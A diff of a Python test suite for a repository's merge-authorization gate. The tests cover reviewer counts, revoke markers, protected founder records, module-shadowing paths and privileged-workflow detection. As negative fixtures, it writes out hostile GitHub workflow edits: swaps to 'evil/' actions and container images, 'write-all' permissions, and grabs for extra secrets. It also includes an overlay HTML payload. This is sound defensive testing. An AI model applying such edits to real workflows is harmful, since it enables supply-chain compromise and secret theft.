@@ -31,10 +31,10 @@ GRANT = {"contract": "gaia-oneshot-grant-v1", "repository": "gaia-research/gaia-
          "grantedAt": "2026-12-22T00:00:00Z", "expiresAt": "2026-12-29T00:00:00Z"}
 TRAILERS = (f"Gaia-OneShot-Profile: steward-maintenance@1\nGaia-OneShot-Grant: #77\n"
             f"Gaia-OneShot-Run: {RUN}\nGaia-OneShot-Executor: executor-1\n")
-CODE = ["src/gaia_cli/graph.py", "tests/test_graph.py"]  # neither guarded nor visitor-facing
+CODE = ["scripts/exportGexf.py", "tests/test_graph.py"]  # neither guarded nor visitor-facing
 ALLCHECKS = sorted(set(PROFILE["requiredChecks"]) | {n for e in PROFILE["conditionalChecks"] for n in e["checks"]})
-PYTHONCHECKS = ["Test, Build, and Smoke Test", "Ruff Multi-Tier Lint Gate", "Calibration Drift Gate",
-                "PR guards (vocabulary, taxonomy, version stamp, HTML sinks, licenses)"]
+PYTHONCHECKS = ["Test, Build, and Smoke Test", "Ruff Multi-Tier Lint Gate",
+                "PR guards (vocabulary, taxonomy, version stamp, HTML sinks, licenses)", "Calibration Drift Gate"]
 
 
 def marker(body, author="founder", at="2026-12-22T02:00:00Z", updated=None):
@@ -48,6 +48,9 @@ def review(reviewer="reviewer-1", verdict="approve", head=HEAD, **kw):
 def design(reviewer="designer-1", verdict="none", basis="equivalent", head=HEAD, **kw):
     stated = f" basis={basis}" if basis is not None else ""
     return marker(f"<!-- gaia-oneshot-design v1 head={head} verdict={verdict}{stated} reviewer={reviewer} -->", **kw)
+
+
+TWO = [review(), review("reviewer-2")]
 
 
 def run(name, conclusion="success", status="completed", at="1", app=15368):
@@ -114,7 +117,7 @@ def testEngineeringRepairLandsWithReceipt():
     assert receipt["profile"] == "steward-maintenance" and receipt["runId"] == RUN and receipt["grantIssue"] == 77
     assert receipt["reviewers"] == ["reviewer-1"] and receipt["reviewer"] == "reviewer-1"
     assert receipt["design"] is None and receipt["guardPaths"] == []
-    assert set(receipt["conditionalChecks"]) == set(PYTHONCHECKS)
+    assert set(receipt["conditionalChecks"]) == set(PYTHONCHECKS[:3])
 
 
 @pytest.mark.parametrize("files", [
@@ -125,6 +128,7 @@ def testEngineeringRepairLandsWithReceipt():
      "docs/tree.md", "docs/sitemap.xml", "docs/u/mattpocock/index.html", "registry/registry.md",
      "skill-trees/mattpocock/skill-tree.md"],
     ["scripts/exportGexf.py", "scripts/environment/setup.sh"],
+    ["docs/meta/2026-12-SWEEP.md", "docs/meta/posts.json"],
 ])
 def testRepresentativeStewardDiffsLandWithOneReview(files):
     allows(decide(snapshot(files=files)))
@@ -144,6 +148,84 @@ def testKillSwitchAndProfileRemovalStopTheRoute():
     policy = copy.deepcopy(POLICY)
     del policy["oneShot"]["profiles"]["steward-maintenance"]
     refuses(decide(snapshot(), policy=policy), "not on the one-shot allowlist")
+
+
+def testClosingTheTrackingIssueEndsTheGrant():
+    for state in ("closed", None, "OPEN"):
+        snap = snapshot()
+        snap["grantIssue"]["state"] = state
+        refuses(decide(snap), "grant issue is not open")
+
+
+def testAClosedIntakeIssueEndsACurationGrantToo():
+    from tests.test_oneshot_merge_gate import decide as curationDecide, snapshot as curationSnapshot
+    snap = curationSnapshot()
+    snap["grantIssue"]["state"] = "closed"
+    refuses(curationDecide(snap), "grant issue is not open")
+
+
+@pytest.mark.parametrize("body", [
+    "gaia-oneshot-revoke", "gaia-oneshot-revoke\r\nstop now", "Stopping this.\r\ngaia-oneshot-revoke\r\n",
+    "Stop.\rgaia-oneshot-revoke\r", "`gaia-oneshot-revoke`", f"  `gaia-oneshot-revoke {RUN}`\r\n",
+    f"gaia-oneshot-revoke {RUN}", "```\r\ngaia-oneshot-revoke\r\n```", f"gaia-oneshot-revoke `{RUN}`"])
+def testRevokeCommentIsReadAsPeopleTypeIt(body):
+    snap = snapshot()
+    snap["grantIssue"]["comments"].append(marker(body))
+    refuses(decide(snap), "admin revoke marker")
+
+
+@pytest.mark.parametrize("body", [
+    "To stop this, comment `gaia-oneshot-revoke`.", "gaia-oneshot-revoke oneshot-ffffffffffff", "see gaia-oneshot-revoke"])
+def testMentioningTheRevokeMarkerDoesNotRevoke(body):
+    snap = snapshot()
+    snap["grantIssue"]["comments"].append(marker(body))
+    allows(decide(snap))
+
+
+def testCrlfBodiesReadLikeAnyOther():
+    allows(decide(snapshot(pullRequest={"body": "Landing.\r\n\r\n" + TRAILERS.replace("\n", "\r\n")})))
+    doubled = TRAILERS.replace("\n", "\r\n") + "Gaia-OneShot-Run: oneshot-ffffffffffff\n"
+    refuses(decide(snapshot(pullRequest={"body": doubled})), "more than once")
+
+
+REVIEWTEXT = f"<!-- gaia-oneshot-review v1 head={HEAD} "
+
+
+@pytest.mark.parametrize("body", [
+    REVIEWTEXT + "verdict=reject reviewer=rev-b -->", REVIEWTEXT + "verdict=Changes reviewer=rev-b -->",
+    REVIEWTEXT + "verdict=changes reviewer=rev b -->", REVIEWTEXT + "verdict=changes reviewer=rev-b reason=x -->",
+    REVIEWTEXT + "verdict=changes", REVIEWTEXT.upper() + "VERDICT=CHANGES REVIEWER=B -->",
+    f"<!-- gaia-oneshot-review v2 head={HEAD} verdict=changes reviewer=b -->",
+    f"<!-- gaia-oneshot-review head: {HEAD[:9]}, verdict: changes -->",
+    f"<!--\r\ngaia-oneshot-review v1\r\nhead = {HEAD}\r\nverdict=changes reviewer=b -->",
+    f"<!-- gaia-oneshot-design v1 head={HEAD} verdict=design basis=new layout reviewer=d2 -->",
+    f"<!-- gaia-oneshot-design v1 head={HEAD} verdict=Design reviewer=d2 -->",
+])
+def testAnUnreadableMarkerForThisHeadBlocksUntilItIsDeleted(body):
+    bad = marker(body, at="2026-12-22T03:00:00Z")
+    good = [review(), design()]
+    decision = decide(snapshot(files=["docs/js/atlas-core.js"], comments=[*good, bad]))
+    refuses(decision, "unreadable")
+    refuses(decision, "delete that comment")
+    later = [review(at="2026-12-22T04:00:00Z"), design(at="2026-12-22T04:00:00Z")]
+    refuses(decide(snapshot(files=["docs/js/atlas-core.js"], comments=[*good, bad, *later])), "unreadable")
+    outsider = {**bad, "author": "outsider"}
+    allows(decide(snapshot(files=["docs/js/atlas-core.js"], comments=[*good, outsider])))
+
+
+@pytest.mark.parametrize("body", [
+    "Please post a gaia-oneshot-review marker once CI is green.", "`gaia-oneshot-design` is still missing.",
+    f"Reviewed {HEAD}, all good.", f"<!-- gaia-oneshot-review v1 head={OLDHEAD} verdict=reject reviewer=b -->",
+    f"The gaia-oneshot-review marker is above. --> The head is {HEAD}.",
+])
+def testProseAboutMarkersDoesNotBlock(body):
+    allows(decide(snapshot(comments=[review(), marker(body)])))
+
+
+def testAnUnreadableReviewMarkerBlocksCurationToo():
+    from tests.test_oneshot_merge_gate import decide as curationDecide, review as curationReview, snapshot as curationSnapshot
+    bad = marker(REVIEWTEXT + "verdict=reject reviewer=rev-b -->")
+    refuses(curationDecide(curationSnapshot(prComments=[curationReview(), bad])), "unreadable review marker")
 
 
 def testMixedDiffTakesTheStrictestGate():
@@ -175,7 +257,22 @@ ABSOLUTE = [
     "src/gaia_cli/data/trust/sigstore-trusted-root.jsonl",
     "src/gaia_cli/trustMagnitude.py", "src/gaia_cli/grading.py", "src/gaia_cli/taxonomy.py", "src/gaia_cli/origin.py",
     "src/gaia_cli/frozen.py", "src/gaia_cli/authz.py", "src/gaia_cli/evidence.py", "src/gaia_cli/promotion.py",
-    "src/gaia_cli/curation/authorization.py",
+    "src/gaia_cli/curation/authorization.py", "src/gaia_cli/benchmarkCatalog.py", "src/gaia_cli/structuralGraph.py",
+    "src/gaia_cli/suiteMembership.py", "src/gaia_cli/registryMaps.py", "src/gaia_cli/redaction.py",
+    "scripts/generateNamedIndex.py", "src/gaia_cli/versioning.py", "tests/test_validate.py", "scripts/sync_bundled_schemas.py",
+    "src/gaia_cli/steward/campaigns.py", "src/gaia_cli/steward/prmaintenance/executor.py",
+    "src/gaia_cli/steward/prmaintenance/coordination.py", "src/gaia_cli/steward/prmaintenance/cli.py",
+    "src/gaia_cli/steward/issuehygiene/executor.py", "src/gaia_cli/steward/issuehygiene/closure.py",
+    "src/gaia_cli/steward/issuehygiene/questions.py",
+    ".agents/skills/x/CLAUDE.local.md", "src/gaia_cli/AGENTS.override.md", ".claude/settings.json", ".claude/agents/a.md",
+    ".agents/skills/x/.claude/settings.json", ".agents/plugins/p.json", "scripts/.codex/config.toml",
+    # what Python would import instead of a floored module, and compiled files anywhere
+    "src/gaia_cli/trustMagnitude/__init__.py", "src/gaia_cli/authz/__init__.py", "src/gaia_cli/oneshot/__init__.py",
+    "src/gaia_cli/steward/policy/__init__.py", "src/gaia_cli/commands/dev/oneshotCmd/__init__.py",
+    "src/gaia_cli/trustMagnitude.abi3.so", "src/gaia_cli/grading/__init__.pyc", "src/gaia_cli/origin.pyi",
+    "src/gaia_cli/trustMagnitude/deep/data.txt", "scripts/pr_merge_authorization/__init__.py", "scripts/generateNamedIndex.pyc",
+    "scripts/yaml/__init__.pyc", "scripts/yaml/__init__.abi3.so", "tests/yaml/__init__.pyc", "scripts/json.so",
+    "src/gaia_cli/x.pyd", "src/gaia_cli/__pycache__/registry.cpython-312.pyc", "scripts/a.pth", "scripts/sitecustomize.py",
     "pyproject.toml", "uv.lock", "package.json", "scripts/steward-browser/package-lock.json", "wrangler.toml",
     "worker/index.js", "workers/x.js", ".githooks/pre-commit", ".mcp.json", "scripts/compress-assets.requirements.txt",
     "tests/pytest.ini", "scripts/.gitattributes",
@@ -225,7 +322,7 @@ MIRROR = "src/gaia_cli/data/registry/schema/meta.json"
 @pytest.mark.parametrize("path", [
     MIRROR, "src/gaia_cli/data/registry/schema/evidence/benchmark-result.schema.json",
     "src/gaia_cli/CLAUDE.md", "src/gaia_cli/GEMINI.md"])
-def testSchemaMirrorAndDeveloperReferencesLandWithTwoReviewers(path):
+def testSchemaMirrorAndDeveloperReferencesLandWithTwoReviewers(path):  # and see testMirrorMayOnlyBeModified
     refuses(decide(snapshot(files=[path])), "only 1 of 2")
     receipt = allows(decide(snapshot(files=[path], comments=[review(), review("reviewer-2")])))
     assert receipt["guardPaths"] == [path]
@@ -263,6 +360,72 @@ def testTrackedFilesCurationProfilesListAreNeverOnTheAbsoluteFloor():
                 assert not absoluteFloorMatches(path), path
 
 
+def testEveryFlooredModuleHasItsShadowFormsFloored():
+    for pattern in gate.ABSOLUTEFLOOR:
+        if pattern.endswith(".py") and "*" not in pattern:
+            stem = pattern[:-3]
+            for form in (f"{stem}/__init__.py", f"{stem}/x/y.txt", f"{stem}.cpython-312-x86_64-linux-gnu.so", f"{stem}.pyi",
+                         f"{stem.upper()}/__init__.py"):
+                assert absoluteFloorMatches(form), form
+
+
+def importsOf(path):
+    """Repository files a module imports, by static reading."""
+    import ast
+    source = ROOT / path
+    package = list(Path(path).with_suffix("").parts[1:-1]) if path.startswith("src/") else []
+    names = set()
+    for node in ast.walk(ast.parse(source.read_text(encoding="utf-8"))):
+        if isinstance(node, ast.Import):
+            names.update(alias.name for alias in node.names)
+        elif isinstance(node, ast.ImportFrom):
+            above = package[:len(package) - node.level + 1] if node.level else []
+            module = ".".join([*above, *([node.module] if node.module else [])])
+            names.update([module, *(f"{module}.{alias.name}" for alias in node.names)])
+    found = set()
+    for name in filter(None, names):
+        parts = name.split(".")
+        for base in ("src", "scripts"):
+            for candidate in (Path(base, *parts).with_suffix(".py"), Path(base, *parts, "__init__.py")):
+                if (ROOT / candidate).is_file():
+                    found.add(candidate.as_posix())
+    return found
+
+
+def testWhatAFlooredModuleImportsIsFlooredOrGuarded():
+    """The trust engine, authorization and Steward ceilings are only as fixed as what they import."""
+    tracked = subprocess.run(["git", "ls-files", "src/*.py", "scripts/*.py"], cwd=ROOT, capture_output=True, text=True,
+                             check=True).stdout.splitlines()
+    floored = [f for f in tracked if absoluteFloorMatches(f)]
+    assert "src/gaia_cli/trustMagnitude.py" in floored and "scripts/generateNamedIndex.py" in floored
+    loose = {f: sorted(d for d in importsOf(f) if not absoluteFloorMatches(d) and not pathMatches(d, PROFILE["guardPaths"]))
+             for f in floored}
+    assert {f: d for f, d in loose.items() if d} == {}
+
+
+def testScriptsThatPrivilegedWorkflowsRunAreGuardedOrFloored():
+    import re
+    runs = {}
+    for path in WORKFLOWS.glob("*.yml"):
+        if path.name.endswith(".lock.yml"):
+            continue
+        text = path.read_text(encoding="utf-8")
+        if path.name in gate.TIMEOUTONLYWORKFLOWS or gate.holdsPrivilege(WorkflowReader(text).read()):
+            live = "\n".join(line for line in text.split("\n") if not line.lstrip().startswith("#"))
+            named = re.findall(r"(?<![\w/])(scripts/[\w./-]+\.(?:py|sh|js|mjs|ts))\b", live)
+            named += [m.replace(".", "/") + ".py" for m in re.findall(r"-m (scripts\.[\w.]+)", live)]
+            runs.update({script: path.name for script in named if (ROOT / script).is_file()})
+    assert "scripts/assemble_gaia.py" in runs and "scripts/upstream_watcher/watcher.py" in runs
+    assert {s: w for s, w in runs.items()
+            if not absoluteFloorMatches(s) and not pathMatches(s, PROFILE["guardPaths"])} == {}
+
+
+@pytest.mark.parametrize("name", ["docs/meta/a.xht", "docs/meta/a.xml", "docs/reports/a.shtml", "docs/meta/a.pdf",
+                                  "docs/meta/a.mp4", "docs/reports/x/a.wasm"])
+def testReportFoldersTakeOnlyKnownTypes(name):
+    refuses(decide(snapshot(files=[name], comments=[*TWO, design(basis="generated")])), "outside profile")
+
+
 # --- default floor and its exceptions -------------------------------------------------
 
 def testDefaultFloorStillBindsWhereTheProfileHasNoException():
@@ -280,7 +443,7 @@ def testExceptionsHelpOnlyTheirOwnProfile():
 
 
 @pytest.mark.parametrize("added,path", [
-    ("src/gaia_cli/graph.py", "src/gaia_cli/graph.py"), ("src/**", "src/gaia_cli/graph.py"),
+    ("scripts/buildSkillsIndex.py", "scripts/buildSkillsIndex.py"), ("scripts/build*.py", "scripts/buildSkillsIndex.py"),
     ("**/*.html", "docs/about.html")])
 def testPolicyAddedFloorPathsCannotBeExcepted(added, path):
     policy = copy.deepcopy(POLICY)
@@ -337,25 +500,27 @@ def testSecondGuardReviewMustBeAnotherPersonOnThisHead(second):
 
 
 @pytest.mark.parametrize("path", [
-    "scripts/yaml.py", "scripts/yaml/__init__.py", "scripts/json.so", "scripts/lib/requests.py", "tests/pytest.py",
-    "tests/yaml/__init__.py", "scripts/YAML.PY"])
-def testAnAddedModuleThatCouldShadowAnImportIsGuardCode(path):
-    snap = snapshot(files=[path], statuses={path: "added"})
-    refuses(decide(snap), "only 1 of 2")
-    allows(decide(snapshot(files=[path], statuses={path: "added"}, comments=[review(), review("reviewer-2")])))
+    "scripts/yaml.py", "scripts/yaml/__init__.py", "scripts/lib/requests.py", "scripts/deep/er/tool.sh", "tests/pytest.py",
+    "tests/yaml/__init__.py", "scripts/YAML.PY", "src/gaia_cli/newModule.py", "src/gaia_cli/json/__init__.py"])
+def testAnAddedCodeFileIsGuardCode(path):
+    refuses(decide(snapshot(files=[path], statuses={path: "added"})), "only 1 of 2")
+    allows(decide(snapshot(files=[path], statuses={path: "added"}, comments=TWO)))
     refuses(decide(snapshot(files=[path], statuses={path: None})), "only 1 of 2")
 
 
-def testRenamingOntoAShadowingNameIsGuardCode():
-    snap = snapshot(files=["scripts/yaml.py"], previous=["src/gaia_cli/old.py"], statuses={"scripts/yaml.py": "renamed"})
+def testRenamingOntoANewNameIsGuardCode():
+    snap = snapshot(files=["scripts/yaml.py"], previous=["scripts/exportGexf.py"], statuses={"scripts/yaml.py": "renamed"})
     refuses(decide(snap), "only 1 of 2")
 
 
 @pytest.mark.parametrize("path,status", [
-    ("scripts/exportGexf.py", "modified"), ("scripts/exportGexf.py", "removed"), ("tests/test_new.py", "added"),
-    ("src/gaia_cli/newModule.py", "added")])
-def testOtherModuleChangesStillNeedOneReviewer(path, status):
-    allows(decide(snapshot(files=["src/gaia_cli/graph.py", path], statuses={path: status})))
+    ("scripts/buildSkillsIndex.py", "modified"), ("scripts/buildSkillsIndex.py", "removed"), ("tests/test_new.py", "added")])
+def testOtherScriptAndTestChangesStillNeedOneReviewer(path, status):
+    allows(decide(snapshot(files=CODE + [path], statuses={path: status})))
+
+
+def testAnUnlistedModuleOfTheCliStillNeedsTwoReviewers():
+    refuses(decide(snapshot(files=["src/gaia_cli/windowsLinks.py"])), "only 1 of 2")
 
 
 def testGuardMatchingIgnoresCase():
@@ -386,13 +551,15 @@ def testEditedOrSelfPostedReviewBlocks():
 # --- design attestation ---------------------------------------------------------------------
 
 FRONTEND = ["docs/js/atlas-core.js", "docs/meta/2026-10-YGGDRASIL-IV/data.frag", "docs/badges/index.html",
-            "docs/samples/nav.html", "scripts/generateOgCards.py", "scripts/atlas/prerender.mjs"]
+            "docs/samples/nav.html", "scripts/generateOgCards.py", "scripts/atlas/prerender.mjs",
+            "scripts/build_docs.py", "scripts/injectJsonLd.py", "scripts/contentEngine/templates/report.html.j2",
+            "src/gaia_cli/graph.py", "src/gaia_cli/tui/tokens.py"]
 
 
 @pytest.mark.parametrize("path", FRONTEND)
 def testFrontendSourceNeedsADesignAttestation(path):
-    refuses(decide(snapshot(files=[path])), "no design attestation")
-    receipt = allows(decide(snapshot(files=[path], comments=[review(), design(basis="equivalent,accessibility")])))
+    refuses(decide(snapshot(files=[path], comments=TWO)), "no design attestation")
+    receipt = allows(decide(snapshot(files=[path], comments=[*TWO, design(basis="equivalent,accessibility")])))
     assert receipt["design"] == {"verdict": "none", "basis": ["equivalent", "accessibility"], "reviewer": "designer-1"}
     assert receipt["frontendPaths"] == [path]
 
@@ -470,16 +637,101 @@ def testMovedPageSourceCountsAsAMovedPage():
     refuses(decide(snap), "added, removed or renamed page")
 
 
+def testCodeAndAPageTogetherNeedAnAttestation():
+    """A page the build regenerates is judged by the same build, so its code cannot vouch for it."""
+    for page in ("docs/u/mattpocock/index.html", "docs/graph/gaia.svg"):
+        allows(decide(snapshot(files=[page, "docs/graph/gaia.json"])))  # a plain regeneration
+        for code in ("scripts/exportGexf.py", "src/gaia_cli/windowsLinks.py"):
+            files = [code, page]
+            refuses(decide(snapshot(files=files, comments=TWO)), "no design attestation")
+            receipt = allows(decide(snapshot(files=files, comments=[*TWO, design(basis="generated")])))
+            assert receipt["frontendPaths"] == [page]
+
+
+def testReviewersGeneratorPayloadsRefuse():
+    about = "docs/about.html"
+    region = {about: {"base": PAGE, "head": PAGE.replace("318", "<section style=position:fixed>318</section>")}}
+    for code in ("scripts/build_docs.py", "scripts/buildSkillsIndex.py"):
+        refuses(decide(snapshot(files=[code, about], contents=region, comments=TWO)), "no design attestation")
+    refuses(decide(snapshot(files=["scripts/injectJsonLd.py", "docs/u/mattpocock/index.html"])), "no design attestation")
+
+
+NOTPAGEWRITERS = {
+    "scripts/check_html_sinks.py": "reads pages", "scripts/check_hex_colors.py": "reads pages",
+    "scripts/pr_merge_authorization.py": "absolute floor", "scripts/pr_guards.py": "reads pages",
+    "scripts/validate_redaction.py": "reads pages", "scripts/lexicon/check-lexicon.ts": "reads pages",
+    "scripts/badge_reconcile.py": "reads badge links in other repositories",
+    "scripts/plan_badge_provisioning.py": "writes README snippets for other repositories",
+    "scripts/ev_stats_patch.py": "evidence/ page, outside the profile",
+    "scripts/generateRealSkills.py": "registry/ page, outside the profile",
+    "scripts/inspectTrustMagnitude.py": "local report", "scripts/inspect_skill.html": "local report",
+    "scripts/leaderboard.html": "local report", "scripts/steward_collect_browser_render.js": "reads rendered pages",
+    "scripts/publication_context.py": "path names", "scripts/review_meta_close.py": "path names",
+    "src/gaia_cli/impl.py": "local tree.html for the user", "src/gaia_cli/commands/graph_cmd.py": "path names",
+}
+
+
+def testEveryPageWriterIsAFrontendPath():
+    """A new HTML or SVG writer must be listed, or be named above with the reason it is not one."""
+    markup = r"<svg|<html|<!doctype html|<style|<section|write_text\(.*html|\.html\.j2"
+    found = subprocess.run(["git", "grep", "-lIiE", markup, "--", "scripts", "src"], cwd=ROOT, capture_output=True, text=True,
+                           check=True).stdout.splitlines()
+    unlisted = [f for f in found if not pathMatches(f, PROFILE["frontendPaths"]) and not absoluteFloorMatches(f)
+                and f not in NOTPAGEWRITERS and "/steward/" not in f]
+    assert unlisted == []
+
+
+# --- founder records ---------------------------------------------------------------------------
+
+EXISTINGRECORDS = [
+    "founder/handovers/2026-11-november-closeout/CAMPAIGN.md", "founder/reports/upstream-backlog-2026-11/CAMPAIGN.md",
+    "founder/handovers/archive/YGGDRASIL_II_RATIFICATION_2026-07-07.md",
+    "founder/handovers/2026-11-november-closeout/FOUNDER_DECISIONS_2026-11-30.md",
+    "founder/handovers/2026-11-november-closeout/founder-choices-2026-12-01-design.json",
+    "founder/handovers/archive/2026-11-14-leonxlnx-cook-intake-2446/FOUNDER-RULING.md",
+    "founder/reports/steward-campaign-2026-11-05/FOUNDER_RULING_SUITE_CAP_2026-11-08.md"]
+
+
+@pytest.mark.parametrize("path", EXISTINGRECORDS)
+@pytest.mark.parametrize("status", ["modified", "removed", "renamed", "changed", None])
+def testAnExistingFounderRecordNeverChanges(path, status):
+    assert (ROOT / path).is_file()
+    refuses(decide(snapshot(files=[path], comments=TWO, statuses={path: status})), "existing founder record")
+
+
+def testMovingAFounderRecordRefusesAndAddingOneNeedsTwoReviewers():
+    moved = snapshot(files=["founder/handovers/old.md"], previous=[EXISTINGRECORDS[0]], comments=TWO,
+                     statuses={"founder/handovers/old.md": "renamed"})
+    refuses(decide(moved), "existing founder record")
+    for new in ("founder/reports/steward-2026-12/FOUNDER_RULING_2026-12-22.md", "founder/reports/x/Founder Choices.json"):
+        refuses(decide(snapshot(files=[new], statuses={new: "added"})), "only 1 of 2")
+        allows(decide(snapshot(files=[new], statuses={new: "added"}, comments=TWO)))
+    allows(decide(snapshot(files=["founder/reports/steward-2026-12/RUN.md"])))  # an ordinary campaign record
+
+
+def testEveryRecordCitedAsAuthorityIsProtected():
+    import re
+    sources = [ROOT / n for n in ("META.md", "GOVERNANCE.md", "CONTEXT.md")] + sorted((ROOT / "src" / "gaia_cli").rglob("*.py"))
+    cited = {m for f in sources for m in re.findall(r"founder/(?:handovers|reports)/[A-Za-z0-9_./-]+\.(?:md|json)",
+                                                    f.read_text(encoding="utf-8"))}
+    existing = sorted(c for c in cited if (ROOT / c).is_file())
+    assert existing and [c for c in existing if not gate.founderRecord(c)] == []
+
+
 # --- named records ---------------------------------------------------------------------------
 
 RECORD = "registry/named/mattpocock/grill-me.md"
-TWO = [review(), review("reviewer-2")]
 
 
 @pytest.mark.parametrize("status", ["added", "removed", "renamed", "changed", None])
 def testNamedRecordsMayOnlyBeModified(status):
     allows(decide(snapshot(files=[RECORD], comments=TWO)))
     refuses(decide(snapshot(files=[RECORD], comments=TWO, statuses={RECORD: status})), "may only modify existing files")
+
+
+@pytest.mark.parametrize("status", ["added", "removed", "renamed", None])
+def testMirrorMayOnlyBeModified(status):
+    refuses(decide(snapshot(files=[MIRROR], comments=TWO, statuses={MIRROR: status})), "may only modify existing files")
 
 
 def testRenamedRecordAndMissingStatusesRefuse():
@@ -494,17 +746,22 @@ def testRenamedRecordAndMissingStatusesRefuse():
 @pytest.mark.parametrize("name", PYTHONCHECKS)
 def testConditionalCheckMustBeGreenWhenTheDiffCouldAffectIt(name):
     others = [run(n) for n in ALLCHECKS if n != name]
-    refuses(decide(snapshot(checks=others)), name)  # never ran
-    refuses(decide(snapshot(checks=others + [run(name, app=999)])), name)  # not GitHub Actions
-    refuses(decide(snapshot(checks=others + [run(name, "skipped")])), name)
-    refuses(decide(snapshot(checks=others + [run(name, at="1"), run(name, "cancelled", at="2")])), name)
-    allows(decide(snapshot(checks=others), final=False))
+
+    def judged(checks, **kw):
+        return decide(snapshot(files=["src/gaia_cli/windowsLinks.py"], comments=TWO, checks=checks), **kw)
+
+    refuses(judged(others), name)  # never ran
+    refuses(judged(others + [run(name, app=999)]), name)  # not GitHub Actions
+    refuses(judged(others + [run(name, "skipped")]), name)
+    refuses(judged(others + [run(name, at="1"), run(name, "cancelled", at="2")]), name)
+    allows(judged(others, final=False))
+    allows(judged(others + [run(name)]))
 
 
 def testConditionalChecksFollowThePaths():
-    docs = [run(n) for n in PROFILE["requiredChecks"]] + [run(PYTHONCHECKS[3])]
+    docs = [run(n) for n in PROFILE["requiredChecks"]] + [run(PYTHONCHECKS[2])]
     receipt = allows(decide(snapshot(files=["docs/agents/domain.md"], checks=docs)))
-    assert receipt["conditionalChecks"] == [PYTHONCHECKS[3]]
+    assert receipt["conditionalChecks"] == [PYTHONCHECKS[2]]
     refuses(decide(snapshot(files=["docs/agents/domain.md", "tests/test_graph.py"], checks=docs)), PYTHONCHECKS[0])
 
 
@@ -546,6 +803,7 @@ def testConditionalChecksAreRealJobsWhoseFiltersCoverTheirPaths():
 
 WF = ".github/workflows/sdk-tests.yml"
 SHA = "3d3c42e5aac5ba805825da76410c181273ba90b1"
+# A read-only workflow: no write permission, no secret but the repository's own token.
 PLAIN = """name: Nightly
 on:
   schedule:
@@ -565,6 +823,7 @@ jobs:
         with:
           persist-credentials: false
       - name: Sweep
+        if: ${{ github.event_name == 'schedule' }}
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
@@ -583,9 +842,12 @@ def swapped(old, new, base=PLAIN):
     return base.replace(old, new, 1)
 
 
+def testThePlainFixtureIsReadOnly():
+    assert not gate.holdsPrivilege(WorkflowReader(PLAIN).read())
+
+
 @pytest.mark.parametrize("head", [
     swapped("    runs-on: ubuntu-latest\n", "    runs-on: ubuntu-latest\n    timeout-minutes: 20\n"),
-    swapped("actions/checkout@v4", f"actions/checkout@{SHA} # v4"),
     swapped("python sweep.py", "python sweep.py --all\n          python report.py"),
     swapped("ubuntu-latest", "ubuntu-24.04"),
     swapped("      # check out\n", ""),
@@ -627,6 +889,11 @@ PRIVILEGE = [
     swapped("runs-on: ubuntu-latest", "runs-on: ubuntu-latest\n    container: evil/image"),
     # actions
     swapped("actions/checkout@v4", "evil/checkout@v4"), swapped("actions/checkout@v4", f"evil/checkout@{SHA}"),
+    swapped("actions/checkout@v4", f"actions/checkout@{SHA}"),  # a pin nobody can check from here
+    # conditions
+    swapped("${{ github.event_name == 'schedule' }}", "always()"),
+    swapped("        if: ${{ github.event_name == 'schedule' }}\n", ""),
+    swapped("    runs-on: ubuntu-latest\n", "    runs-on: ubuntu-latest\n    if: false\n"),
     swapped("actions/checkout@v4", "actions/checkout@v5"), swapped("actions/checkout@v4", f"actions/checkout@{SHA[:39]}"),
     swapped("      - name: Sweep\n", "      - uses: evil/action@v1\n      - name: Sweep\n"),
     # a job that would answer for a check the gate relies on, or hide from it
@@ -694,6 +961,15 @@ PRIVILEGEDBASES = [
     (WF, swapped("on:\n  schedule:\n    - cron: '7 3 * * *'\n", "on:\n  workflow_run:\n    workflows: [Nightly]\n")),
     (WF, swapped("Nightly sweep", "Schema + DAG + Integrity Checks")),
     (WF, swapped("Nightly sweep", "'Test, Build, and Smoke Test'")),
+    # a write permission at workflow or job level, or a secret of its own
+    (WF, swapped("permissions:\n  contents: read\njobs", "permissions:\n  contents: read\n  issues: write\njobs")),
+    (WF, swapped("permissions:\n  contents: read\njobs", "permissions: write-all\njobs")),
+    (WF, swapped("      contents: read\n    steps", "      contents: read\n      actions: 'write'\n    steps")),
+    (WF, swapped("secrets.GITHUB_TOKEN", "secrets.TYPESAFE_API_KEY")),
+    (WF, swapped("secrets.GITHUB_TOKEN", "secrets.GITHUB_TOKEN || secrets['PAT']")),
+    (WF, swapped("secrets.GITHUB_TOKEN", "secrets.GITHUB_TOKEN_ADMIN")),
+    # no permissions stated anywhere: the repository's default applies, whatever it is
+    (WF, swapped("permissions:\n  contents: read\njobs", "jobs").replace("    permissions:\n      contents: read\n", "")),
 ]
 
 
@@ -710,9 +986,9 @@ def testGateDefiningAndPrivilegedWorkflowsOnlyGainTimeouts(path, base):
         swapped(runsOn, runsOn + "    timeout-minutes: ${{ 5 }}\n", base),
         swapped(runsOn, runsOn + "    timeout-minutes: 20\n    if: false\n", base),
         swapped(runsOn, "    timeout-minutes: 20\n", base),
-        # the right text in the wrong place: a script line, a permission scope, an input, a matrix
+        # the right text in the wrong place: a script line, the top level, an input
         swapped("          python sweep.py", "          timeout-minutes: 5\n          python sweep.py", base),
-        swapped("  contents: read\njobs", "  contents: read\n  timeout-minutes: 5\njobs", base),
+        swapped("jobs:\n", "  timeout-minutes: 5\njobs:\n", base) if "read\njobs" in base else base + " ",
         swapped("          persist-credentials: false\n", "          persist-credentials: false\n          timeout-minutes: 5\n", base),
     ):
         refuses(workflow(head, base=base, path=path), "may only gain timeout-minutes")
@@ -726,6 +1002,42 @@ def testRulesetCheckNamesAreGateDefiningToo():
 def testBecomingPrivilegedIsJudgedAsPrivileged():
     head = swapped("on:\n  schedule:\n    - cron: '7 3 * * *'\n", "on: pull_request_target\n")
     refuses(workflow(head), "may only gain timeout-minutes")
+
+
+READONLYWORKFLOWS = {
+    "arbor-upstream-check.yml", "cli-wrapper.yml", "curation-semantic.yml", "fast-track-ci.yml",
+    "pr-author-identity.yml", "sdk-tests.yml", "source-curation-dry-run.yml"}
+
+
+def testOnlyReadOnlyWorkflowsMayChangeAScript():
+    """The structural tier, file by file. A workflow that gains a write token leaves it by itself."""
+    policy, _ = loadPolicy(POLICY)
+    required = gate.requiredCheckNames(policy["oneShot"], {})
+    structural = set()
+    for path in WORKFLOWS.glob("*.yml"):
+        if path.name.endswith(".lock.yml"):
+            continue
+        doc = WorkflowReader(path.read_text(encoding="utf-8")).read()
+        if not (path.name in gate.TIMEOUTONLYWORKFLOWS or gate.holdsPrivilege(doc) or gate.definesRequiredCheck(doc, required)
+                or set(gate.triggersOf(doc)) & set(gate.PRIVILEGEDTRIGGERS)):
